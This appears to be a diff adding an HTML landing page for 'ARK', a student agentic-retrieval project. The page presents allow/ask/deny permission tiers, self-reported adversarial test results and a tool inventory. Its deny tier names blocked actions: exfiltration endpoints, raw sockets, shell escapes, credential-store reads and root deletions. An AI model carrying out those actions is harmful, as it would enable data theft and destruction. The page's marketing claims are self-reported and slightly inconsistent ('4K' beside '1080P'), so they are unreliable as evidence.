+<!-- The Three Dominant Tri-Tier Cards -->
+<div class="grid grid-cols-1 lg:grid-cols-3 gap-gutter">
+<!-- TIER 1: ALLOW -->
+<div class="reveal-on-scroll p-space-lg rounded-2xl bg-surface-container shadow-xl flex flex-col justify-between space-y-space-md transition-all hover:translate-y-[-4px] border border-secondary/20 is-revealed">
+<div class="space-y-space-sm">
+<div class="flex items-center justify-between">
+<span class="px-2.5 py-1 rounded-full bg-secondary-container/20 text-secondary font-label-code-sm text-label-code-sm font-bold flex items-center gap-1.5">
+<span class="w-2 h-2 rounded-full bg-secondary animate-pulse"></span>
+                ALLOW
+              </span>
+<span class="font-label-code-sm text-label-code-sm text-on-surface-variant">TIER 01</span>
+</div>
+<h3 class="font-headline-md text-headline-md text-secondary font-bold">Immediate Dispatch</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              Safe, bounded actions proceed immediately without user intervention. Confined strictly to read operations and local in-memory synthesis.
+            </p>
+<div class="space-y-2 pt-2">
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-secondary text-[16px]">check_circle</span>
+<span class="">Read-only document queries</span>
+</div>
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-secondary text-[16px]">check_circle</span>
+<span class="">Indexed semantic search</span>
+</div>
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-secondary text-[16px]">check_circle</span>
+<span class="">Code AST parsing &amp; complexity math</span>
+</div>
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-secondary text-[16px]">check_circle</span>
+<span class="">Workspace indexing &amp; embeddings</span>
+</div>
+</div>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-low text-on-surface-variant font-label-code-sm text-label-code-sm space-y-1 shadow-inner"><div class="text-secondary font-semibold">AUTHORIZATION: PROCEEDS IMMEDIATELY</div><div class="">Bounded low-risk actions // Auditable log</div></div>
+</div>
+<!-- TIER 2: ASK -->
+<div class="reveal-on-scroll p-space-lg rounded-2xl bg-surface-container shadow-xl flex flex-col justify-between space-y-space-md transition-all hover:translate-y-[-4px] border border-primary/30 is-revealed">
+<div class="space-y-space-sm">
+<div class="flex items-center justify-between"><span class="">CHALLENGE: #AUTH-7719</span><span class="text-on-surface-variant">ONE-TIME USE // SHA-256 BOUND</span></div>
+<h3 class="font-headline-md text-headline-md text-primary font-bold">Human Approval</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">A real approval request requiring human confirmation before continuing. Approvals are bound to a real SHA-256 hash of the full action identity (task, tool, capability, risk, arguments) and can be used exactly once.</p>
+<div class="space-y-2 pt-2">
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-primary text-[16px]">help</span>
+<span class="">Filesystem file writes &amp; replaces</span>
+</div>
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-primary text-[16px]">help</span>
+<span class="">Sandboxed Python runtime invocation</span>
+</div>
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-primary text-[16px]">help</span>
+<span class="">Web searches accessing external domains</span>
+</div>
+<div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-primary text-[16px]">help</span>
+<span class="">Automation script batch processing</span>
+</div>
+</div>
+</div>
+<!-- Interactive Approval Simulator Card -->
+<div class="p-space-sm rounded-lg bg-surface-container-low text-on-surface-variant space-y-2 shadow-inner">
+<div class="flex justify-between items-center text-primary font-label-code-sm text-label-code-sm font-semibold"><span class="">CHALLENGE: #AUTH-7719</span><span class="text-on-surface-variant">ONE-TIME USE // SHA-256 BOUND</span></div>
+<div class="font-label-code-sm text-label-code-sm text-on-surface bg-surface-container-lowest p-1.5 rounded">
+              write_file("build.py", diff=+18 lines)
+            </div>
+<div class="flex gap-2 pt-1" id="ask-tier-actions">
+<button class="flex-1 py-1 rounded bg-primary text-on-primary font-label-code-sm text-label-code-sm font-bold hover:bg-primary-fixed" onclick="document.getElementById('ask-status').innerText='[GRANTED: NONCE VALIDATED]'; document.getElementById('ask-status').className='text-secondary font-semibold';">Approve</button>
+<button class="flex-1 py-1 rounded bg-surface-variant text-on-surface font-label-code-sm text-label-code-sm hover:bg-surface-bright" onclick="document.getElementById('ask-status').innerText='[REJECTED: ABORT TRIGGERED]'; document.getElementById('ask-status').className='text-error font-semibold';">Reject</button>
+</div>
+<div class="font-label-code-sm text-label-code-sm text-on-surface-variant text-center pt-0.5" id="ask-status">
+              Awaiting security operator signature...
+            </div>
+</div>
+</div>
+<!-- TIER 3: DENY -->
+<div class="reveal-on-scroll p-space-lg rounded-2xl bg-surface-container shadow-xl flex flex-col justify-between space-y-space-md transition-all hover:translate-y-[-4px] border border-error-container/30 is-revealed"><div class="space-y-space-sm"><div class="flex items-center justify-between"><span class="px-2.5 py-1 rounded-full bg-error-container/40 text-error font-label-code-sm text-label-code-sm font-bold flex items-center gap-1.5"><span class="w-2 h-2 rounded-full bg-error"></span> DENY</span><span class="font-label-code-sm text-label-code-sm text-on-surface-variant">TIER 03</span></div><h3 class="font-headline-md text-headline-md text-error font-bold">Zero-Override Block</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Refused before anyone is even asked — irreversible destructive actions like permanent deletion or shell escapes are rejected immediately by hard invariant rules.</p><div class="space-y-2 pt-2"><div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm"><span class="material-symbols-outlined text-error text-[16px]">block</span><span class="">Host root / filesystem deletions</span></div><div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm"><span class="material-symbols-outlined text-error text-[16px]">block</span><span class="">Interactive shell escape vectors</span></div><div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm"><span class="material-symbols-outlined text-error text-[16px]">block</span><span class="">Exfiltration endpoints &amp; raw sockets</span></div><div class="flex items-center gap-2 text-on-surface font-label-code-sm text-label-code-sm"><span class="material-symbols-outlined text-error text-[16px]">block</span><span class="">Direct credential store memory reads</span></div></div></div><div class="p-space-sm rounded-lg bg-surface-container-low text-on-surface-variant font-label-code-sm text-label-code-sm space-y-1 shadow-inner"><div class="text-error font-semibold">HARD REFUSAL // Invariant rule enforcement</div><div class="">Isolation: Kernel Jail Level 4 // Immediate Freeze</div></div></div>
+</div>
+<!-- Highlighted Breakthrough Quote Box -->
+<div class="reveal-on-scroll p-space-lg rounded-2xl bg-surface-container-high shadow-2xl relative overflow-hidden border border-primary/25 is-revealed">
+<div class="absolute -right-8 -bottom-8 opacity-10 pointer-events-none">
+<svg class="text-primary" fill="none" height="220" viewBox="0 0 24 24" width="220">
+<path d="M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5" stroke="currentColor" stroke-width="1.5"></path>
+</svg>
+</div>
+<div class="relative z-10 space-y-space-sm max-w-4xl">
+<div class="flex items-center gap-2 text-primary font-label-code-sm text-label-code-sm">
+<span class="material-symbols-outlined text-[18px]">verified</span>
+            ADVERSARIAL INTEGRITY VERIFICATION NOTE
+          </div>
+<blockquote class="font-headline-md text-headline-md text-on-surface font-bold italic leading-snug">
+            "I didn't just build this. I tried to break it — with a stolen approval token. It held."
+          </blockquote>
+<div class="p-space-sm rounded-lg bg-surface-container-lowest font-label-code-sm text-label-code-sm text-on-surface-variant space-y-1"><div class="text-secondary font-semibold">DEFENSE RESULT // NONCE EXPIRED AT LAYER 2</div><div class="text-on-surface">The DENY guarantee was tested adversarially: a real, validly-issued approval for one action was deliberately used to try to authorize a different, DENY-classified action — it had no effect.</div><div class="text-outline">HASH_VERIFY: sha256_mismatch_action_identity • IP: 127.0.0.1 sandbox • ACTION: ABORT_AND_LOG</div></div>
+</div>
+</div>
+</div>
+</section>
+<!-- ================================================================= -->
+<!-- SECTION 5: PROOF, NOT CLAIMS                                      -->
+<!-- ================================================================= -->
+<section class="relative py-space-xl px-margin bg-surface" id="proof">
+<div class="max-w-6xl mx-auto space-y-space-lg">
+<div class="space-y-space-xs max-w-2xl reveal-on-scroll is-revealed">
+<div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-surface-container-high text-primary font-label-code-sm text-label-code-sm border border-primary/20">
+<span class="material-symbols-outlined text-[16px]">bug_report</span>
+          EMPIRICAL FAILURE ANALYSIS
+        </div>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold">
+          Every safety claim here was tested against real attempts to break it.
+        </h2>
+<p class="font-body-md text-body-md text-on-surface-variant">
+          Empirical failure analysis from adversarial chaos tests and deliberate layer dismantling. We publish real bugs we caused and fixed.
+        </p>
+</div>
+<!-- Audit Timeline Cards -->
+<div class="space-y-space-md">
+<!-- Finding 1 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md flex flex-col md:flex-row items-start gap-space-md border border-surface-variant/30 is-revealed">
+<div class="px-3 py-1.5 rounded bg-surface-container-high font-label-code-sm text-label-code-sm text-primary font-bold whitespace-nowrap">
+            FINDING 01
+          </div>
+<div class="space-y-1 flex-1">
+<div class="flex flex-wrap items-center justify-between gap-2">
+<h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">The step_id Concurrency Collision</h3>
+<span class="px-2 py-0.5 rounded bg-secondary-container/20 text-secondary font-label-code-sm text-label-code-sm">RESOLVED // LEASE LOCK</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              Discovered during concurrent tool runs where step_id collision silently blocked real task workflows. When two independent agent sub-graphs requested tool executions inside the same millisecond window, non-monotonic ID generation caused lease starvation.
+            </p>
+<div class="p-2 bg-surface-container-low rounded font-label-code-sm text-label-code-sm text-on-surface">
+              Patch: Implemented atomic monotonic sequencing with isolated runtime session UUIDs and Redis distributed leases.
+            </div>
+</div>
+</div>
+<!-- Finding 2 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md flex flex-col md:flex-row items-start gap-space-md border border-surface-variant/30 is-revealed">
+<div class="px-3 py-1.5 rounded bg-surface-container-high font-label-code-sm text-label-code-sm text-primary font-bold whitespace-nowrap">
+            FINDING 02
+          </div>
+<div class="space-y-1 flex-1">
+<div class="flex flex-wrap items-center justify-between gap-2">
+<h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">The Phantom SSE Endpoint</h3>
+<span class="px-2 py-0.5 rounded bg-secondary-container/20 text-secondary font-label-code-sm text-label-code-sm">RESOLVED // BIDIRECTIONAL HEARTBEAT</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              Uncovered an edge-case streaming connection that only looked live while background executor threads were zombie-locked. Clients believed generation was continuing while the orchestrator was permanently stalled awaiting a dangling socket response.
+            </p>
+<div class="p-2 bg-surface-container-low rounded font-label-code-sm text-label-code-sm text-on-surface">
+              Patch: Replaced blind SSE pipes with bidirectional heartbeat monitors. Connections auto-drop and safely roll back state after 3000ms idle.
+            </div>
+</div>
+</div>
+<!-- Finding 3 -->
+<div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md flex flex-col md:flex-row items-start gap-space-md border border-surface-variant/30 is-revealed">
+<div class="px-3 py-1.5 rounded bg-surface-container-high font-label-code-sm text-label-code-sm text-primary font-bold whitespace-nowrap">
+            FINDING 03
+          </div>
+<div class="space-y-1 flex-1"><div class="flex flex-wrap items-center justify-between gap-2"><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold">Three-Layer Defense-in-Depth Dismantle Test</h3><span class="px-2 py-0.5 rounded bg-secondary-container/20 text-secondary font-label-code-sm text-label-code-sm">VERIFIED // DEFENSE HOLDS</span></div><p class="font-body-sm text-body-sm text-on-surface-variant">Three Independent Defense-in-Depth Checks: Validated by deliberately disabling each defensive layer one at a time (Token validation → AST inspection → Sandboxed kernel jail) and re-testing. Confirmed all three layers operate independently and redundantly.</p><div class="p-2 bg-surface-container-low rounded font-label-code-sm text-label-code-sm text-on-surface">Verification: Kernel cgroup isolation caught all escape payloads even when user-space token verifiers were spoofed in lab tests.</div></div>
+</div>
+</div>
+</div>
+</section>
+<!-- ================================================================= -->
+<!-- SECTION 6: THE TOOLS                                              -->
+<!-- ================================================================= -->
+<section class="relative py-space-xl px-margin bg-surface-container-lowest border-t border-surface-variant/20" id="tools">
+<div class="max-w-6xl mx-auto space-y-space-lg">
+<div class="space-y-space-xs max-w-2xl reveal-on-scroll is-revealed"><div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-surface-container-high text-primary font-label-code-sm text-label-code-sm border border-primary/20"><span class="material-symbols-outlined text-[16px]">construction</span> TOOL INVENTORY</div><h2 class="font-headline-lg text-headline-lg text-on-surface font-bold">11 real, permission-gated tools.</h2><p class="font-body-md text-body-md text-on-surface-variant">The system has 11 real, permission-gated tools spanning filesystem operations, single- and multi-document reasoning, code analysis, live web search, audio transcription, and desktop awareness.</p></div>
+<!-- 7 Tools Responsive Bento Grid -->
+<div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-space-md"><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-secondary/20 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-secondary"><span class="material-symbols-outlined text-[20px]">folder_open</span></span><span class="px-2 py-0.5 rounded bg-secondary-container/20 text-secondary font-label-code-sm text-label-code-sm font-semibold">ALLOW</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">list_sandbox_files</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Lists files inside ARK's own sandboxed directory.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: filesystem.read</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">edit_document</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">write_sandbox_file</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Writes a file inside the sandbox, only after human approval.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: filesystem.write</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-error-container/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-error"><span class="material-symbols-outlined text-[20px]">delete_forever</span></span><span class="px-2 py-0.5 rounded bg-error-container/40 text-error font-label-code-sm text-label-code-sm font-semibold">DENY</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">delete_sandbox_file</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Refused outright, before any human is asked — deletion is irreversible.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: filesystem.delete</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">terminal</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">run_sandbox_python</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Executes Python code with a static import allow-list, output cap, and audit logging.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: python.execute</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">menu_book</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">ask_document</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Answers questions grounded in a document the user has already provided.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: document.qa</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">find_in_page</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">discover_and_answer</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Searches a user-designated folder to find and answer from the relevant file(s), including across multiple documents at once.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: document.discovery</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">account_tree</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">analyze_codebase</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Reviews source code for security and quality issues.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: code.analyze</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">public</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">search_web</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Retrieves and cites live web search results.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: web.search</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">graphic_eq</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">transcribe_and_answer_audio</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Transcribes speech and answers questions grounded in the transcript.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: audio.qa</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">desktop_windows</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">list_open_applications</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Lists currently open application windows by title and process name only — no screen content, no screenshots, no OCR.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: desktop.read</div></div><div class="reveal-on-scroll p-space-md rounded-xl bg-surface-container shadow-md space-y-space-sm flex flex-col justify-between border border-surface-variant/30 is-revealed"><div class="space-y-space-xs"><div class="flex items-center justify-between"><span class="p-2 rounded-lg bg-surface-container-high text-primary"><span class="material-symbols-outlined text-[20px]">lock_open</span></span><span class="px-2 py-0.5 rounded bg-primary-container/20 text-primary font-label-code-sm text-label-code-sm font-semibold">ASK</span></div><h3 class="font-headline-sm text-headline-sm text-on-surface font-semibold font-mono">read_unrestricted_file</h3><p class="font-body-sm text-body-sm text-on-surface-variant">Reads a file anywhere on disk, gated behind an explicit opt-in setting and a hard-coded exclusion list for system/credential paths.</p></div><div class="font-label-code-sm text-label-code-sm text-outline">Capability: filesystem.read_unrestricted</div></div></div>
+</div>
+</section>
+<!-- ================================================================= -->
+<!-- SECTION 7: CLOSING & TERMINAL SHOWCASE                            -->
+<!-- ================================================================= -->
+<section class="relative py-space-xl px-margin bg-surface border-t border-surface-variant/20" id="closing">
+<div class="max-w-5xl mx-auto text-center space-y-space-lg">
+<div class="space-y-space-xs max-w-2xl mx-auto reveal-on-scroll is-revealed">
+<div class="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-surface-container-high text-primary font-label-code-sm text-label-code-sm border border-primary/20">
+<span class="material-symbols-outlined text-[16px]">play_circle</span>
+          SYSTEM TELEMETRY DEMO
+        </div>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold">
+          Watch it work.
+        </h2>
+<p class="font-body-md text-body-md text-on-surface-variant">
+          See the permission engine intercept an adversarial escalation live in 4K.
+        </p>
+</div>
+<!-- Video / Terminal Player Showcase Mock -->
+<div class="reveal-on-scroll relative rounded-2xl bg-surface-container-lowest shadow-2xl overflow-hidden text-left border border-surface-variant/50 is-revealed">
+<!-- Terminal Title Bar -->
+<div class="px-space-md py-space-sm bg-surface-container-high flex items-center justify-between">
+<div class="flex items-center gap-2">
+<span class="w-3 h-3 rounded-full bg-error"></span>
+<span class="w-3 h-3 rounded-full bg-primary"></span>
+<span class="w-3 h-3 rounded-full bg-secondary"></span>
+<span class="font-label-code-sm text-label-code-sm text-on-surface-variant ml-2">ark-kernel-session-live.mp4 (Recorded Trace)</span>
+</div>
+<span class="font-label-code-sm text-label-code-sm text-secondary uppercase font-semibold">1080P // 60FPS</span>
+</div>
+<!-- Video Simulation Screen Area -->
+<div class="p-space-lg font-label-code-sm text-label-code-sm space-y-3 relative min-h-[280px] flex flex-col justify-center">
+<div class="absolute inset-0 flex items-center justify-center bg-surface-container-lowest/60 z-20 group cursor-pointer" onclick="document.getElementById('playback-alert').classList.remove('hidden')">
+<div class="w-16 h-16 rounded-full bg-primary-container text-on-primary-container flex items-center justify-center shadow-lg group-hover:scale-110 transition-transform">
+<span class="material-symbols-outlined text-[36px]">play_arrow</span>
+</div>
+</div>
+<div class="space-y-1 text-on-surface-variant opacity-60">
+<div class="">[00:00:01] INITIATING AGENTIC RETRIEVAL CORRIDOR...</div>
+<div class="">[00:00:04] EMBEDDING QUERY HASH: 0xa9f84b12c...</div>
+<div class="">[00:00:09] PARSING CANDIDATES: 421 DOCUMENTS SCANNED</div>
+<div class="text-secondary">[00:00:11] RERANK COMPLETE: TOP 4 CANDIDATES VERIFIED VIA NLI</div>
+<div class="text-primary">[00:00:15] AGENT PROPOSES ACTION: mutate_config("/etc/network.conf")</div>
+<div class="text-error font-bold">[00:00:16] KERNEL TRAP: TIER 03 HARD DENY • ACTION QUARANTINED</div>
+</div>
+<div class="hidden absolute z-30 bottom-4 left-4 right-4 p-2 bg-surface-container text-primary text-center rounded font-label-code-sm text-label-code-sm shadow-lg border border-primary/40" id="playback-alert">
+            Demo player initialized: Live session replay ready for interactive review.
+          </div>
+</div>
+</div>
+<!-- Action Buttons -->
+<div class="flex flex-wrap items-center justify-center gap-space-md pt-space-xs reveal-on-scroll is-revealed">
+<a class="px-space-lg py-3 rounded-full bg-primary text-on-primary font-label-code-md text-label-code-md font-bold hover:bg-primary-fixed shadow-lg transition-all" href="http://localhost:5173">
+          Launch Live Sandbox
+        </a>
+<a class="px-space-lg py-3 rounded-full bg-surface-container-high text-on-surface font-label-code-md text-label-code-md hover:bg-surface-bright shadow transition-all border border-surface-variant" href="#pipeline">
+          Inspect Architecture Paper
+        </a>
+</div>
+<!-- Team Credits & Academic Attribution -->
+<div class="reveal-on-scroll pt-space-lg border-t border-surface-variant/30 text-on-surface-variant font-label-code-sm text-label-code-sm flex flex-col sm:flex-row items-center justify-between gap-space-sm max-w-4xl mx-auto is-revealed">
+<div class="text-left space-y-1"><div class="text-on-surface font-semibold uppercase">Major Project — 2026</div><div class="">Department of CSE-AIML</div><div class="">AMC Engineering College</div></div>
+<div class="text-right space-y-1">
+<div class="text-primary font-semibold">ARK Research Group</div>
+<div class="">Autonomous Systems &amp; Neural Defense Lab</div>
+<div class="text-secondary">All Authorization Hashes Auditable &amp; Logged</div>
+</div>
+</div>
+</div>
+</section>
+</div>
+<script>
+  // Simple Constellation Node Graph Canvas Animation with parallax support
+  (function() {
+    const canvas = document.getElementById('ark-constellation');
+    if (!canvas) return;
+    const ctx = canvas.getContext('2d');
+    let width = canvas.width = canvas.offsetWidth;
+    let height = canvas.height = canvas.offsetHeight;
+    let scrollY = window.pageYOffset;
+
+    window.addEventListener('resize', function() {
+      width = canvas.width = canvas.offsetWidth;
+      height = canvas.height = canvas.offsetHeight;
+    });
+
+    window.addEventListener('scroll', function() {
+      scrollY = window.pageYOffset;
+    }, { passive: true });
+
+    const numNodes = 34;
+    const nodes = [];
+
+    for (let i = 0; i < numNodes; i++) {
+      nodes.push({
+        baseX: Math.random() * width,
+        baseY: Math.random() * height,
+        x: Math.random() * width,
+        y: Math.random() * height,
+        vx: (Math.random() - 0.5) * 0.45,
+        vy: (Math.random() - 0.5) * 0.45,
+        depth: Math.random() * 0.4 + 0.1, // Parallax depth factor
+        radius: Math.random() * 2 + 1
+      });
+    }
+
+    function draw() {
+      ctx.clearRect(0, 0, width, height);
+
+      // Draw Connections
+      for (let i = 0; i < nodes.length; i++) {
+        for (let j = i + 1; j < nodes.length; j++) {
+          const dx = nodes[i].x - nodes[j].x;
+          const dy = nodes[i].y - nodes[j].y;
+          const dist = Math.sqrt(dx * dx + dy * dy);
+
+          if (dist < 140) {
+            ctx.strokeStyle = 'rgba(232, 163, 61, ' + (0.24 - dist / 580) + ')';
+            ctx.lineWidth = 1;
+            ctx.beginPath();
+            ctx.moveTo(nodes[i].x, nodes[i].y);
+            ctx.lineTo(nodes[j].x, nodes[j].y);
+            ctx.stroke();
+          }
+        }
+      }
+
+      // Draw Nodes with slight parallax response
+      for (let i = 0; i < nodes.length; i++) {
+        const n = nodes[i];
+        n.x += n.vx;
+        n.y += n.vy;
+
+        if (n.x < 0 || n.x > width) n.vx *= -1;
+        if (n.y < 0 || n.y > height) n.vy *= -1;
+
+        // Apply visual render with parallax offset
+        const renderY = n.y - (scrollY * n.depth * 0.35);
+
+        ctx.fillStyle = '#ffc16c';
+        ctx.beginPath();
+        ctx.arc(n.x, renderY % height + (renderY < 0 ? height : 0), n.radius, 0, Math.PI * 2);
+        ctx.fill();
+      }
+
+      requestAnimationFrame(draw);
+    }
+
+    draw();
+  })();
+
+  // Scrollytelling IntersectionObserver & Parallax Controller
+  (function() {
+    const revealElements = document.querySelectorAll('.reveal-on-scroll');
+    const heroEmblem = document.getElementById('hero-logo-wrapper');
+    const heroEmblemContainer = document.getElementById('hero-emblem-container');
+
+    // 1. Intersection Observer for sequential reveal
+    const observer = new IntersectionObserver((entries, obs) => {
+      entries.forEach(entry => {
+        if (entry.isIntersecting) {
+          entry.target.classList.add('is-revealed');
+        }
+      });
+    }, {
+      root: null,
+      threshold: 0.12,
+      rootMargin: '0px 0px -40px 0px'
+    });
+
+    revealElements.forEach(el => observer.observe(el));
+
+    // 2. Parallax and dynamic emblem scaling on scroll
+    let ticking = false;
+    window.addEventListener('scroll', () => {
+      if (!ticking) {
+        window.requestAnimationFrame(() => {
+          const scrollY = window.pageYOffset;
+          if (heroEmblem && scrollY < 900) {
+            // Emblem moves slower than scroll rate (rate ~0.35), scales slightly down and fades smoothly
+            const rate = scrollY * 0.28;
+            const scale = Math.max(0.72, 1 - scrollY * 0.0004);
+            const opacity = Math.max(0.15, 1 - scrollY * 0.0016);
+            heroEmblem.style.transform = `translate3d(0, ${rate}px, 0) scale(${scale})`;
+            heroEmblem.style.opacity = opacity;
+          }
+          ticking = false;
+        });
+        ticking = true;
+      }
+    }, { passive: true });
+  })();
+</script></main><footer class="w-full bg-surface-container-lowest text-on-surface-variant py-space-xl relative z-10 border-t border-surface-variant/30"><div class="w-full px-margin"><div class="grid grid-cols-1 md:grid-cols-4 gap-gutter mb-space-xl"><div class="space-y-space-sm md:col-span-2"><div class="flex items-center gap-space-sm"><div class="flex items-center gap-2 bg-surface-container-low px-space-sm py-1 rounded-lg border border-primary/20"><img alt="ARK Emblem Small" class="w-5 h-5 rounded-full object-cover" src="assets/ark-emblem.jpg"><span class="font-headline-sm text-headline-sm text-on-surface font-bold tracking-wider">ARK</span></div><span class="font-label-code-sm text-label-code-sm text-primary-container font-semibold uppercase">Agentic Retrieval Engine</span></div><p class="font-body-sm text-body-sm text-on-surface-variant max-w-md">Verifiable autonomous reasoning, deterministic authorization gateways, and independently tested defense-in-depth safety.</p></div><div class="space-y-space-xs"><div class="font-label-code-md text-label-code-md uppercase text-on-surface font-semibold">Academic Provenance</div><div class="font-body-sm text-body-sm text-on-surface-variant">Department of CSE-AIML</div><div class="font-body-sm text-body-sm text-on-surface-variant">AMC Engineering College</div><div 